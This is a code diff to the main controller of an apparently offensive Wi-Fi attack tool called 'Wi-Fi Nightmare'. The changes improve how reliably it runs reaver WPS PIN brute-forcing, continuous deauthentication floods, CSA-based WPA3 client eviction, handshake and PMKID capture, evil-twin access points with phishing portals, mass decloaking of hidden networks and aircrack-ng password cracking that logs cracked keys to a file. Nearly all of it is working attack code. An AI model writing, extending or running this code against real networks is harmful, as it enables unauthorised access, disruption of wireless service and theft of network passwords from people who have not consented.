@@ -26,6 +26,10 @@ from wifi_nightmare.config import (
     C_GREEN, C_RED, C_YELLOW, C_CYAN, C_WHITE, C_GREY, C_RESET,
     BAUDRATE, HANDSHAKES_DIR, ESP_HTML_LIMIT
 )
+try:
+    from wifi_nightmare.config import APP_NAME
+except ImportError:
+    APP_NAME = "Wi-Fi Nightmare"
 import wifi_nightmare.utils as utils
 import wifi_nightmare.ui as ui
 import wifi_nightmare.portals as portals
@@ -90,6 +94,7 @@ class WifiGTR:
         self.card_mgr = CardManager()
         self.sniffer_interface = interface
         self.injector_interface = interface
+        self.original_injector_interface = None
         
         utils.check_root()
         utils.check_interface_exists(self.interface)
@@ -117,9 +122,12 @@ class WifiGTR:
         roles = self.card_mgr.auto_assign_roles(preferred_iface=self.interface)
         if roles.get("mode") == "dual":
             self.sniffer_interface = roles["sniffer"]
-            self.injector_interface = roles["injector"]
+            self.original_injector_interface = roles["injector"]
+            if self.sniffer_interface != self.interface:
+                self.sniffer_interface = utils.enable_monitor_mode(self.sniffer_interface)
+            utils.run_command(["ip", "link", "set", self.sniffer_interface, "up"])
             # Enable monitor on secondary adapter as well
-            self.injector_interface = utils.enable_monitor_mode(self.injector_interface)
+            self.injector_interface = utils.enable_monitor_mode(self.original_injector_interface)
             utils.run_command(["ip", "link", "set", self.injector_interface, "up"])
             print(f"{C_GREEN}[+] Multi-Card Aggregation ACTIVE:{C_RESET}")
             print(f"    - Sniffer (Continuous Capture): {C_CYAN}{self.sniffer_interface}{C_RESET}")
@@ -127,6 +135,7 @@ class WifiGTR:
         else:
             self.sniffer_interface = self.interface
             self.injector_interface = self.interface
+            self.original_injector_interface = None
         
         # 2. Connect to ESP32 (if port provided)
         if self.serial_port:
@@ -169,7 +178,7 @@ class WifiGTR:
         logger.info(f"VIF info: {self.vif_info}")
 
         # 4. Start Scanner
-        self.scanner = NetworkScanner(self.interface, self.db)
+        self.scanner = NetworkScanner(self.sniffer_interface, self.db)
         self.main_loop()
 
     def main_loop(self):
@@ -198,6 +207,7 @@ class WifiGTR:
                 elif choice == '2': # Client Monitor
                     if not self.scanner: 
                         print(f"{C_RED}[!] Error: Scanner not initialized.{C_RESET}")
+                        time.sleep(1.5)
                         continue
                     monitor = ClientMonitor(self.scanner)
                     monitor.start()
@@ -231,6 +241,13 @@ class WifiGTR:
             print(f"{C_RED}[!] Pixie Dust module not available.{C_RESET}")
             input("Press Enter...")
             return
+
+        if not self._ensure_injector_ready(channel):
+            print(f"{C_RED}[!] WPS attack aborted: no usable monitor interface.{C_RESET}")
+            input("Press Enter to return to menu...")
+            return
+
+        self._lock_channel(channel)
 
         print(f"\n{C_CYAN}--- WPS ATTACK SUITE ---{C_RESET}")
         print(f"Target  : {C_GREEN}{ssid}{C_RESET}")
@@ -268,36 +285,43 @@ class WifiGTR:
                 if shutil.which("reaver"):
                     try_test = input(f"\n{C_YELLOW}[?] Automatically test these PINs against target with reaver? (y/n) [y]: {C_RESET}").strip().lower()
                     if try_test != 'n':
-                        utils.run_command(["ip", "link", "set", self.sniffer_interface, "up"])
-                        utils.run_command(["iw", "dev", self.injector_interface, "set", "channel", str(channel)])
+                        self._lock_channel(channel)
                         for pin in pins:
                             print(f"\n{C_YELLOW}[*] Testing PIN: {pin} on {utils.mask_bssid(bssid)} (Channel {channel})...{C_RESET}")
                             cmd = ["reaver", "-i", self.injector_interface, "-b", bssid, "-c", str(channel), "-p", pin, "-vv", "-N", "-T", "1"]
                             proc = subprocess.Popen(cmd, stdout=subprocess.PIPE, stderr=subprocess.STDOUT, text=True)
                             success = False
+                            aborted = False
                             psk = ""
                             try:
-                                while proc.poll() is None:
-                                    line = proc.stdout.readline()
-                                    if not line:
-                                        time.sleep(0.05)
-                                        continue
+                                for line in iter(proc.stdout.readline, ''):
                                     l_str = line.strip()
                                     if "WPA PSK:" in l_str:
-                                        psk = l_str.split("WPA PSK:")[-1].strip().strip("'\"").split()[0]
+                                        psk = l_str.split("WPA PSK:", 1)[-1].strip().strip("'\"")
                                         success = True
                                         print(f"\n{C_GREEN}[+] [SUCCESS] Correct PIN Found: {pin} | PSK: {psk}{C_RESET}")
                                         self.db.save(bssid, ssid)
                                         self.db.update_wps_info(bssid, pin, psk)
-                                        proc.terminate()
                                         break
-                                    elif "WPS transaction failed" in l_str or "Pin cracked in" in l_str:
+                                    elif "WPS transaction failed" in l_str:
                                         break
                             except KeyboardInterrupt:
-                                proc.terminate()
+                                aborted = True
                                 print(f"\n{C_YELLOW}[*] PIN testing aborted by user.{C_RESET}")
-                                break
-                            if success:
+                            finally:
+                                try:
+                                    if proc.poll() is None:
+                                        proc.terminate()
+                                        proc.wait(timeout=2)
+                                except Exception:
+                                    try:
+                                        proc.kill()
+                                        proc.wait(timeout=2)
+                                    except Exception:
+                                        pass
+                                if proc.stdout:
+                                    proc.stdout.close()
+                            if success or aborted:
                                 break
                 else:
                     print(f"\n{C_GREY}[i] Install 'reaver' (sudo apt install reaver) to automatically test PINs.{C_RESET}")
@@ -364,11 +388,14 @@ class WifiGTR:
             return
 
         try:
-            from evil_twin_software import SoftwareEvilTwin, preflight_cloudflared
+            from wifi_nightmare.evil_twin_software import SoftwareEvilTwin, preflight_cloudflared
         except ImportError:
-            print(f"{C_RED}[!] Software Evil Twin module not found.{C_RESET}")
-            input("Press Enter...")
-            return
+            try:
+                from evil_twin_software import SoftwareEvilTwin, preflight_cloudflared
+            except ImportError:
+                print(f"{C_RED}[!] Software Evil Twin module not found.{C_RESET}")
+                input("Press Enter...")
+                return
 
         cloudflared_bin = preflight_cloudflared()
 
@@ -385,14 +412,14 @@ class WifiGTR:
             time.sleep(1)
             self.run_attack((bssid, channel), mode="handshake", auto_exit=True)
             info = self.db.get_info(bssid)
-            if info and info.get('SSID') and info['SSID'] != "<HIDDEN>":
+            if info and info.get('SSID') and info['SSID'] not in ("<HIDDEN>", "Unknown", ""):
                 ssid = info['SSID']
             if not (info and info.get('Handshake') and os.path.exists(info.get('HSFile', ''))):
                 print(f"{C_RED}[-] Failed to capture handshake.{C_RESET}")
                 input("Press Enter...")
                 return
         else:
-            if info and info.get('SSID') and info['SSID'] != "<HIDDEN>":
+            if info and info.get('SSID') and info['SSID'] not in ("<HIDDEN>", "Unknown", ""):
                 ssid = info['SSID']
 
         if ssid == "<HIDDEN>" or ssid == "Unknown":
@@ -442,11 +469,13 @@ class WifiGTR:
             portal_html=portal_html,
             cloudflared_bin=cloudflared_bin
         )
-        et.run()
-        # A Software Evil Twin run switches the card to AP mode and tears the
-        # monitor VIF down. Restore monitor mode so scanning and every later
-        # injection attack works again instead of failing with "No such device".
-        self._ensure_injector_ready()
+        try:
+            et.run()
+        finally:
+            # A Software Evil Twin run switches the card to AP mode and tears the
+            # monitor VIF down. Restore monitor mode so scanning and every later
+            # injection attack works again instead of failing with "No such device".
+            self._ensure_injector_ready()
         input(f"\n{C_YELLOW}Press Enter to return...{C_RESET}")
 
     def cleanup(self):
@@ -459,9 +488,12 @@ class WifiGTR:
             self.esp_driver.close()
             print(f"{C_GREEN}[+] ESP Stopped.{C_RESET}")
             
-        # Restore the ORIGINAL interface (not self.interface which may have changed to wlan0mon)
+        # Restore the ORIGINAL interface(s) (not wlan0mon which may have been renamed)
         restore_iface = getattr(self, 'original_interface', self.interface)
         utils.restore_managed_mode(restore_iface)
+        orig_inj = getattr(self, 'original_injector_interface', None)
+        if orig_inj and orig_inj != restore_iface:
+            utils.restore_managed_mode(orig_inj)
         
         print(f"{C_YELLOW}[*] Exiting.{C_RESET}")
 
@@ -476,6 +508,8 @@ class WifiGTR:
         of re-showing '<HIDDEN>' while still remembering it (it is also picked
         up again on every later scan through the DB merge in scanner.py).
         """
+        if self.scanner is None:
+            return "Unknown"
         net_info = self.scanner.networks.get(bssid)
         if net_info is None:
             return "Unknown"
@@ -499,8 +533,10 @@ class WifiGTR:
         return current
 
     def scan_workflow(self):
-        # Monitor mode is already enabled in start() — just ensure the interface is up
-        utils.run_command(["ip", "link", "set", self.interface, "up"])
+        if not self._ensure_injector_ready():
+            print(f"{C_RED}[!] Scan aborted: no usable monitor interface.{C_RESET}")
+            input("Press Enter to return to menu...")
+            return
         
         self.run_scanner_process()
         
@@ -518,7 +554,7 @@ class WifiGTR:
             # Refresh the name every iteration: a Reveal/attack may have just
             # decloaked this hidden network and saved the SSID to the DB.
             ssid_name = self._refresh_ssid_from_db(bssid)
-            client_count = len(self.scanner.networks[bssid].get('Clients', []))
+            client_count = len(net_info.get('Clients', []))
             ui.print_target_menu(
                 ssid=ssid_name,
                 bssid=bssid,
@@ -561,6 +597,7 @@ class WifiGTR:
                     if self.esp_driver and self.esp_driver.is_connected:
                         self.run_eviltwin_workflow(bssid, channel, ssid_name)
                     else:
+                        print(f"\n{C_RED}[!] ESP not connected.{C_RESET}")
                         time.sleep(1)
                 elif action == '7': # Software Evil Twin
                     self.run_software_eviltwin(bssid, channel, ssid_name)
@@ -608,46 +645,75 @@ class WifiGTR:
                 except Exception:
                     pass
 
+    def _lock_channel(self, channel):
+        """Bring up active monitor interfaces and lock them to the target channel."""
+        if not channel:
+            return
+        seen = set()
+        for iface in (self.interface, self.sniffer_interface, self.injector_interface):
+            if iface and iface not in seen:
+                seen.add(iface)
+                utils.run_command(["ip", "link", "set", iface, "up"])
+                utils.run_command(["iw", "dev", iface, "set", "channel", str(channel)])
+
     def _ensure_injector_ready(self, channel=None):
-        """Make sure the monitor interface still exists and is in monitor mode.
+        """Make sure the monitor interface(s) still exist and are in monitor mode.
 
         An AP-mode attack (Software / WPA-Enterprise Evil Twin) tears the
         monitor VIF down and switches the card to AP mode. Afterwards the app
-        still thinks the injector is e.g. 'wlan0mon', so every later injection
-        fails with 'No such device'. This detects that, rebuilds monitor mode
-        on the physical card, and re-syncs our interface names.
-        Returns True if a usable monitor interface is ready.
+        still thinks the monitor interface is e.g. 'wlan0mon', so every later
+        scan or injection fails with 'No such device'. This detects that,
+        rebuilds monitor mode on the physical card, and re-syncs interface names.
+        Returns True if usable monitor interface(s) are ready.
         """
         def _is_mon(iface):
             return bool(iface and os.path.exists(f"/sys/class/net/{iface}")
                         and utils._get_iw_mode(iface) == "monitor")
 
-        if _is_mon(self.injector_interface):
+        sniffer_ok = _is_mon(self.sniffer_interface)
+        injector_ok = _is_mon(self.injector_interface)
+
+        if sniffer_ok and injector_ok:
             if channel:
-                utils.run_command(["ip", "link", "set", self.injector_interface, "up"])
-                utils.run_command(["iw", "dev", self.injector_interface, "set", "channel", str(channel)])
+                self._lock_channel(channel)
             return True
 
-        print(f"{C_YELLOW}[*] Monitor interface '{self.injector_interface}' is gone "
-              f"(a prior AP-mode attack reset the card). Rebuilding monitor mode...{C_RESET}")
-        new_iface = utils.enable_monitor_mode(self.original_interface)
-        if new_iface and os.path.exists(f"/sys/class/net/{new_iface}"):
-            # Single-card: sniffer and injector are the same card -> both move.
-            single = (self.sniffer_interface == self.injector_interface)
-            self.interface = new_iface
-            self.sniffer_interface = new_iface
-            self.injector_interface = new_iface
-            if not single:
+        single = (self.sniffer_interface == self.injector_interface)
+
+        if not sniffer_ok:
+            print(f"{C_YELLOW}[*] Monitor interface '{self.sniffer_interface}' is gone "
+                  f"(a prior AP-mode attack reset the card). Rebuilding monitor mode...{C_RESET}")
+            new_iface = utils.enable_monitor_mode(self.original_interface)
+            if new_iface and os.path.exists(f"/sys/class/net/{new_iface}"):
+                self.interface = new_iface
+                self.sniffer_interface = new_iface
+                if self.scanner:
+                    self.scanner.interface = new_iface
+                if single:
+                    self.injector_interface = new_iface
+                    injector_ok = True
+                print(f"{C_GREEN}[+] Monitor mode restored on {new_iface}.{C_RESET}")
+            else:
+                print(f"{C_RED}[!] Could not restore monitor mode on {self.original_interface}. "
+                      f"Try re-running the tool.{C_RESET}")
+                return False
+
+        if not injector_ok:
+            orig_inj = getattr(self, 'original_injector_interface', None) or self.original_interface
+            print(f"{C_YELLOW}[*] Injector interface '{self.injector_interface}' is gone. "
+                  f"Rebuilding monitor mode...{C_RESET}")
+            new_inj = utils.enable_monitor_mode(orig_inj)
+            if new_inj and os.path.exists(f"/sys/class/net/{new_inj}"):
+                self.injector_interface = new_inj
+                print(f"{C_GREEN}[+] Injector monitor mode restored on {new_inj}.{C_RESET}")
+            else:
+                # Fall back to single-card mode on the restored sniffer interface
                 logger.info("Dual-card resync fell back to single interface after AP attack")
-            if channel:
-                utils.run_command(["ip", "link", "set", new_iface, "up"])
-                utils.run_command(["iw", "dev", new_iface, "set", "channel", str(channel)])
-            print(f"{C_GREEN}[+] Monitor mode restored on {new_iface}.{C_RESET}")
-            return True
+                self.injector_interface = self.sniffer_interface
 
-        print(f"{C_RED}[!] Could not restore monitor mode on {self.original_interface}. "
-              f"Try re-running the tool.{C_RESET}")
-        return False
+        if channel:
+            self._lock_channel(channel)
+        return True
 
     def run_deauth_flood(self, bssid, channel, ssid):
         """Standalone continuous Deauth flood.
@@ -673,13 +739,8 @@ class WifiGTR:
             input("Press Enter to return to menu...")
             return
 
-        # Lock both cards to the target channel (injector does the injecting;
-        # in dual-card mode it is a different physical card from the sniffer).
-        utils.run_command(["ip", "link", "set", self.interface, "up"])
-        utils.run_command(["iw", "dev", self.interface, "set", "channel", str(channel)])
-        if self.injector_interface != self.interface:
-            utils.run_command(["ip", "link", "set", self.injector_interface, "up"])
-            utils.run_command(["iw", "dev", self.injector_interface, "set", "channel", str(channel)])
+        # Lock cards to the target channel (sniffer + injector may differ in dual-card mode).
+        self._lock_channel(channel)
 
         inj = self.injector_interface
 
@@ -731,11 +792,14 @@ class WifiGTR:
                 a2 = (pkt.addr2 or "").lower()
                 b = bssid.lower()
                 cm = None
-                if a1 == b and a2 and a2 != "ff:ff:ff:ff:ff:ff" and not a2.startswith("33:33"):
+                if a1 == b and a2 and a2 != b:
                     cm = a2
-                elif a2 == b and a1 and a1 != "ff:ff:ff:ff:ff:ff" and not a1.startswith("33:33"):
+                elif a2 == b and a1 and a1 != b:
                     cm = a1
                 if cm and cm not in clients:
+                    # Skip broadcast / multicast MACs (LSB of first octet is 1)
+                    if (int(cm.split(":")[0], 16) & 1) != 0:
+                        return
                     clients.add(cm)
                     client_vendor[cm] = utils.get_vendor(cm) or "Unknown"
             except Exception:
@@ -839,16 +903,14 @@ class WifiGTR:
             input(f"\n{C_YELLOW}Press Enter to return to menu...{C_RESET}")
             return
 
-        utils.run_command(["ip", "link", "set", self.interface, "up"])
-        utils.run_command(["iw", "dev", self.interface, "set", "channel", str(channel)])
-        if self.injector_interface != self.interface:
-            utils.run_command(["iw", "dev", self.injector_interface, "set", "channel", str(channel)])
+        self._lock_channel(channel)
 
         try:
             from wifi_nightmare.eviction import AdvancedEviction
             engine = AdvancedEviction(self.injector_interface, bssid, channel, ssid)
         except Exception as e:
             print(f"{C_RED}[!] Could not load eviction engine: {e}{C_RESET}")
+            input(f"\n{C_YELLOW}Press Enter to return to menu...{C_RESET}")
             return
 
         pmf_mode = (choice == '2')
@@ -891,14 +953,16 @@ class WifiGTR:
         print(f"Channel  : {C_YELLOW}{channel}{C_RESET}")
         print(f"{C_YELLOW}[i] Injecting CSA frames to evict clients from WPA3 (PMF-protected)...{C_RESET}")
 
-        # Lock the injector card to the target's channel FIRST. Without this,
+        if not self._ensure_injector_ready(channel):
+            print(f"{C_RED}[!] WPA3 downgrade aborted: no usable monitor interface.{C_RESET}")
+            input("Press Enter to return to menu...")
+            return
+
+        # Lock cards to the target's channel FIRST. Without this,
         # the CSA burst below transmits on whatever channel the injector
         # happened to be left on by a previous attack -- the frames never
         # reach this target's clients at all, silently.
-        utils.run_command(["ip", "link", "set", self.interface, "up"])
-        utils.run_command(["iw", "dev", self.interface, "set", "channel", str(channel)])
-        if self.injector_interface != self.interface:
-            utils.run_command(["iw", "dev", self.injector_interface, "set", "channel", str(channel)])
+        self._lock_channel(channel)
 
         try:
             from wifi_nightmare.eviction import AdvancedEviction
@@ -934,7 +998,7 @@ class WifiGTR:
             # 2. Update DB info
             info = self.db.get_info(bssid)
             
-            if info and info.get('SSID') and info['SSID'] != "<HIDDEN>":
+            if info and info.get('SSID') and info['SSID'] not in ("<HIDDEN>", "Unknown", ""):
                 ssid = info['SSID']
                 print(f"{C_GREEN}[+] Target Decloaked: {ssid}{C_RESET}")
 
@@ -953,7 +1017,7 @@ class WifiGTR:
                 return
         else:
             print(f"{C_GREEN}[+] Found valid handshake: {info['HSFile']}{C_RESET}")
-            if info and info.get('SSID') and info['SSID'] != "<HIDDEN>":
+            if info and info.get('SSID') and info['SSID'] not in ("<HIDDEN>", "Unknown", ""):
                 ssid = info['SSID']
         
         # Final check for SSID before starting Evil Twin
@@ -969,6 +1033,7 @@ class WifiGTR:
 
         print(f"{C_CYAN}[*] Proceeding to Evil Twin with SSID: {ssid}{C_RESET}")
 
+        self._ensure_injector_ready(channel)
         if EvilTwinAttack:
             et_attack = EvilTwinAttack(self.esp_driver, self.db, bssid, channel, ssid, interface=self.injector_interface)
             et_attack.run()
@@ -978,6 +1043,14 @@ class WifiGTR:
         input(f"\n{C_YELLOW}Press Enter to return...{C_RESET}")
 
     def run_scanner_process(self):
+        if not HAS_SCAPY or sniff is None:
+            print(f"{C_RED}[!] Scapy is required for live scanning.{C_RESET}")
+            return
+        if self.scanner is None:
+            self.scanner = NetworkScanner(self.sniffer_interface, self.db)
+        else:
+            self.scanner.interface = self.sniffer_interface
+        utils.run_command(["ip", "link", "set", self.sniffer_interface, "up"])
         self.scanner.stop_sniffing = False
 
         with utils.SignalManager() as sig:
@@ -991,6 +1064,7 @@ class WifiGTR:
                         sniff(iface=self.sniffer_interface, prn=self.scanner.packet_handler, count=0, timeout=0.1, store=0)
                     except OSError:
                         utils.run_command(["ip", "link", "set", self.sniffer_interface, "up"])
+                        time.sleep(0.2)
                         continue
 
                     if time.time() - last_print > 0.5:
@@ -998,10 +1072,13 @@ class WifiGTR:
                             self.tui_dashboard.update(self.scanner.networks, self.scanner.lock)
                             self.display_list = self.tui_dashboard.render_rich()
                         else:
-                            self.display_list = ui.print_scan_table(self.interface, self.scanner.networks, self.scanner.lock)
+                            self.display_list = ui.print_scan_table(self.sniffer_interface, self.scanner.networks, self.scanner.lock)
                         last_print = time.time()
             except KeyboardInterrupt:
+                pass
+            finally:
                 self.scanner.stop_sniffing = True
+                hopper.join(timeout=1.0)
 
         print(f"\n{C_YELLOW}[!] Scan Stopped.{C_RESET}")
 
@@ -1020,7 +1097,7 @@ class WifiGTR:
                     bssid = self.display_list[idx - 1]
                     channel = self.scanner.networks[bssid]['Channel']
                     print(f"\n{C_GREEN}[+] Target Selected: {utils.mask_bssid(bssid)} (CH: {channel}){C_RESET}")
-                    utils.run_command(["iw", "dev", self.interface, "set", "channel", str(channel)])
+                    self._lock_channel(channel)
                     return (bssid, channel)
                 else:
                     print(f"{C_RED}[!] Invalid ID. Choose 1-{len(self.display_list)}.{C_RESET}")
@@ -1029,6 +1106,11 @@ class WifiGTR:
                 return None
 
     def run_mass_attack(self):
+        if not self._ensure_injector_ready():
+            print(f"{C_RED}[!] Mass attack aborted: no usable monitor interface.{C_RESET}")
+            input("Press Enter...")
+            return
+
         if not self.display_list:
             print(f"{C_RED}[!] You must Scan first to populate targets.{C_RESET}")
             self.run_scanner_process()
@@ -1040,6 +1122,11 @@ class WifiGTR:
 
         if NetworkAttacker is None:
             print(f"{C_RED}[!] NetworkAttacker module not available.{C_RESET}")
+            input("Press Enter...")
+            return
+
+        if not HAS_SCAPY or sniff is None:
+            print(f"{C_RED}[!] Scapy is required for Mass Attack.{C_RESET}")
             input("Press Enter...")
             return
             
@@ -1057,7 +1144,7 @@ class WifiGTR:
         print(f"\n{C_CYAN}[*] Found {len(hidden_targets)} hidden networks.{C_RESET}")
         try: 
             user_input = input(f"[?] Duration per network (seconds, default 30): ").strip()
-            duration = int(user_input) if user_input else 30
+            duration = max(1, int(user_input)) if user_input else 30
         except ValueError: 
             duration = 30
             
@@ -1066,15 +1153,7 @@ class WifiGTR:
         results_count = 0
         for i, (bssid, channel) in enumerate(hidden_targets):
             print(f"\n{C_WHITE}--- Target {i+1}/{len(hidden_targets)}: {utils.mask_bssid(bssid)} ---{C_RESET}")
-            utils.run_command(["iw", "dev", self.interface, "set", "channel", str(channel)])
-            # NetworkAttacker below injects deauth on self.injector_interface,
-            # NOT self.interface. In dual-card mode those are different
-            # physical cards -- without this, the injector stays parked on
-            # whatever channel the PREVIOUS target left it on while iterating
-            # through multiple hidden networks, so deauth silently misses
-            # every target after the first.
-            if self.injector_interface != self.interface:
-                utils.run_command(["iw", "dev", self.injector_interface, "set", "channel", str(channel)])
+            self._lock_channel(channel)
 
             attacker = NetworkAttacker(
                 interface=self.injector_interface,
@@ -1094,14 +1173,21 @@ class WifiGTR:
                     try:
                         sniff(iface=self.sniffer_interface, prn=attacker.sniffer_callback, count=0, timeout=0.5, store=0)
                     except OSError:
-                        utils.run_command(["ip", "link", "set", self.interface, "up"])
+                        utils.run_command(["ip", "link", "set", self.sniffer_interface, "up"])
+                        time.sleep(0.1)
 
             attacker.stop_attack = True 
             attacker.join_threads()
 
             if attacker.success and attacker.result_data:
-                self.db.save(bssid, attacker.result_data['SSID'])
-                print(f"\n{C_GREEN}[+] SUCCESS: {utils.mask_bssid(bssid)} -> {attacker.result_data['SSID']}{C_RESET}")
+                revealed_ssid = attacker.result_data['SSID']
+                self.db.save(bssid, revealed_ssid)
+                with self.scanner.lock:
+                    if bssid in self.scanner.networks:
+                        self.scanner.networks[bssid]['SSID'] = revealed_ssid
+                        self.scanner.networks[bssid]['Hidden'] = False
+                        self.scanner.networks[bssid]['Known'] = True
+                print(f"\n{C_GREEN}[+] SUCCESS: {utils.mask_bssid(bssid)} -> {revealed_ssid}{C_RESET}")
                 results_count += 1
         
         print(f"\n{C_CYAN}=== Mass Attack Finished. Revealed: {results_count} ==={C_RESET}")
@@ -1109,7 +1195,8 @@ class WifiGTR:
 
     def run_attack(self, target, mode="reveal", auto_exit=False):
         bssid, channel = target
-        current_ssid = self.scanner.networks[bssid]['SSID']
+        net_entry = self.scanner.networks.get(bssid, {}) if self.scanner else {}
+        current_ssid = net_entry.get('SSID', 'Unknown')
         if current_ssid == "<HIDDEN>": current_ssid = "Unknown"
         
         if NetworkAttacker is None:
@@ -1123,15 +1210,7 @@ class WifiGTR:
                 input("\nPress Enter to return to menu...")
             return
 
-        utils.run_command(["ip", "link", "set", self.interface, "up"])
-        utils.run_command(["iw", "dev", self.interface, "set", "channel", str(channel)])
-        # "reveal"/"passive" build NetworkAttacker(interface=self.injector_interface)
-        # below and inject deauth there directly -- unlike mode=="handshake",
-        # which locks the injector's channel itself inside capture_handshake().
-        # Without this, the injector card stays parked on whatever channel it
-        # was last left on and every deauth frame misses this target.
-        if self.injector_interface != self.interface:
-            utils.run_command(["iw", "dev", self.injector_interface, "set", "channel", str(channel)])
+        self._lock_channel(channel)
 
         # --- Native handshake capture (airodump-ng + mdk4/aireplay-ng) ---
         if mode == "handshake":
@@ -1152,13 +1231,20 @@ class WifiGTR:
             )
 
             if result:
-                self.db.save(bssid, current_ssid)
+                if current_ssid not in ("Unknown", "<HIDDEN>", "") or not self.db.get_info(bssid):
+                    self.db.save(bssid, current_ssid)
                 self.db.update_handshake(bssid, True, utils.get_current_time_12h(), filename=result)
                 print(f"\n{C_GREEN}[+] Handshake captured!{C_RESET}")
                 print(f"    File: {result}")
             else:
                 print(f"\n{C_RED}[-] Handshake capture failed{C_RESET}")
 
+            if not auto_exit:
+                input("\nPress Enter to return to menu...")
+            return
+
+        if not HAS_SCAPY or sniff is None:
+            print(f"{C_RED}[!] Scapy is required for {mode} mode.{C_RESET}")
             if not auto_exit:
                 input("\nPress Enter to return to menu...")
             return
@@ -1193,8 +1279,9 @@ class WifiGTR:
                 def _quick_filter(pkt):
                     return pkt.haslayer(Dot11) or pkt.haslayer(EAPOL)
                 try:
-                    sniff(iface=self.sniffer_interface, prn=attacker.sniffer_callback,
-                          store=0, stop_filter=_should_stop, lfilter=_quick_filter)
+                    while sniffer_running.is_set():
+                        sniff(iface=self.sniffer_interface, prn=attacker.sniffer_callback,
+                              store=0, timeout=0.5, stop_filter=_should_stop, lfilter=_quick_filter)
                 except Exception as e:
                     logger.error(f"Sniffer thread crashed: {e}")
             st = threading.Thread(target=_sniffer_thread, daemon=True)
@@ -1274,12 +1361,14 @@ class WifiGTR:
                 time.sleep(0.5)
 
         sniffer_running.clear()
+        st.join(timeout=1.5)
         attacker.stop_attack = True
         attacker.join_threads()
         
         if esp_active:
             self.esp_driver.stop_all()
 
+        already_prompted = False
         if mode == "deauth_only":
             print(f"\n{C_YELLOW}[*] Deauth Attack Finished{C_RESET}")
             print(f"    Target: {utils.mask_bssid(bssid)}")
@@ -1292,7 +1381,7 @@ class WifiGTR:
             
         elif attacker.handshake_captured or attacker.pmkid_captured:
             final_ssid = attacker.target_ssid
-            if final_ssid != "Unknown":
+            if final_ssid not in ("Unknown", "<HIDDEN>", "") or not self.db.get_info(bssid):
                 self.db.save(bssid, final_ssid)
             
             f_type = "PMKID" if attacker.pmkid_captured else "Handshake"
@@ -1305,11 +1394,12 @@ class WifiGTR:
         elif mode == "reveal" and attacker.success:
             self.db.save(bssid, attacker.result_data['SSID'])
             ui.print_attack_summary(attacker.result_data)
+            already_prompted = True
             
         else:
             print("\n[!] Attack Finished/Stopped.")
         
-        if not auto_exit:
+        if not auto_exit and not already_prompted:
             input("\nPress Enter to return to menu...")
 
     def database_workflow(self):
@@ -1339,13 +1429,18 @@ class WifiGTR:
             if 1 <= idx <= len(saved_list):
                 bssid = saved_list[idx - 1]
                 data = self.db.get_info(bssid)
+                if not isinstance(data, dict):
+                    print(f"{C_RED}[-] No handshake file recorded for this network.{C_RESET}")
+                    input("Enter...")
+                    return
                 pcap = data.get('HSFile', '')
                 if not pcap or not os.path.exists(pcap):
                     print(f"{C_RED}[-] File missing.{C_RESET}")
                     input("Enter...")
                     return
-                pwd = input(f"[?] Password for {data['SSID']}: ").strip()
-                result = utils.verify_password(pcap, bssid, data['SSID'], pwd)
+                ssid = data.get('SSID', 'Unknown')
+                pwd = input(f"[?] Password for {ssid}: ")
+                result = utils.verify_password(pcap, bssid, ssid, pwd)
                 if result is True:
                     print(f"\n{C_GREEN}[SUCCESS] Correct Password!{C_RESET}")
                 elif result is None:
@@ -1354,9 +1449,96 @@ class WifiGTR:
                 else:
                     print(f"\n{C_RED}[FAILURE] Incorrect.{C_RESET}")
                 input("Enter...")
+            else:
+                print(f"{C_RED}[!] Invalid ID.{C_RESET}")
+                time.sleep(1)
         else:
             print(f"{C_RED}[!] Invalid ID.{C_RESET}")
             time.sleep(1)
+
+    def _execute_aircrack(self, bssid: str, ssid: str, wordlist: str, pcap: str, cmd_banner: str = None):
+        """Run aircrack-ng on a handshake file and parse the verdict reliably."""
+        cmd = ["aircrack-ng", "-a", "2", "-b", bssid, "-w", wordlist, pcap]
+        banner = cmd_banner or utils.scrub_bssid(" ".join(cmd), bssid)
+        print(f"\n{C_YELLOW}[*] Running: {banner}{C_RESET}")
+        print(f"{C_YELLOW}[*] Ctrl+C to stop...{C_RESET}\n")
+
+        password = None
+        saw_not_in_wordlist = False
+        saw_no_handshake = False
+        proc = None
+
+        def _scan_line(raw_bytes: bytes):
+            nonlocal password, saw_not_in_wordlist, saw_no_handshake
+            text = ui.strip_ansi(raw_bytes.decode(errors="replace"))
+            if "KEY FOUND!" in text:
+                m = re.search(r"KEY FOUND!\s*\[\s*(.*?)\s*\]\s*$", text)
+                if m:
+                    password = m.group(1).strip()
+            elif "Passphrase not in dictionary" in text:
+                saw_not_in_wordlist = True
+            elif "No valid WPA handshakes" in text or re.search(r"\b0\s+handshake", text):
+                saw_no_handshake = True
+
+        try:
+            proc = subprocess.Popen(
+                cmd,
+                stdout=subprocess.PIPE, stderr=subprocess.STDOUT,
+                stdin=subprocess.DEVNULL
+            )
+            buf = b""
+            while True:
+                chunk = proc.stdout.read(4096)
+                if not chunk:
+                    break
+                sys.stdout.write(chunk.decode(errors="replace"))
+                sys.stdout.flush()
+                buf += chunk
+                while b"\n" in buf or b"\r" in buf:
+                    idx_n = buf.find(b"\n")
+                    idx_r = buf.find(b"\r")
+                    if idx_n == -1:
+                        sep = idx_r
+                    elif idx_r == -1:
+                        sep = idx_n
+                    else:
+                        sep = min(idx_n, idx_r)
+                    line, buf = buf[:sep], buf[sep + 1:]
+                    if line:
+                        _scan_line(line)
+            if buf:
+                _scan_line(buf)
+            proc.wait()
+        except KeyboardInterrupt:
+            print(f"\n\n{C_RED}[!] Cracking stopped by user.{C_RESET}")
+            if proc is not None:
+                try:
+                    proc.kill()
+                except Exception:
+                    pass
+                proc.wait()
+            input("\nPress Enter...")
+            return
+        except Exception as e:
+            print(f"\n{C_RED}[!] Error running aircrack-ng: {e}{C_RESET}")
+            input("\nPress Enter...")
+            return
+
+        if password:
+            print(f"\n{C_GREEN}[+] PASSWORD FOUND: {C_WHITE}{password}{C_RESET}")
+            with open("cracked.txt", "a", encoding="utf-8") as f:
+                ts = time.strftime("%Y-%m-%d %H:%M:%S")
+                f.write(f"[{ts}] SSID: {ssid} | MAC: {utils.mask_bssid(bssid)} | Password: {password}\n")
+            print(f"{C_GREEN}    Saved to cracked.txt{C_RESET}")
+        elif saw_no_handshake:
+            print(f"\n{C_RED}[!] No valid WPA handshake in the capture.{C_RESET}")
+            print(f"{C_YELLOW}    Re-capture the handshake first (Option 1), then crack again.{C_RESET}")
+        elif saw_not_in_wordlist:
+            print(f"\n{C_YELLOW}[-] Dictionary exhausted - password not in the wordlist.{C_RESET}")
+        else:
+            print(f"\n{C_YELLOW}[-] Finished - password not found.{C_RESET}")
+
+        input("\nPress Enter...")
 
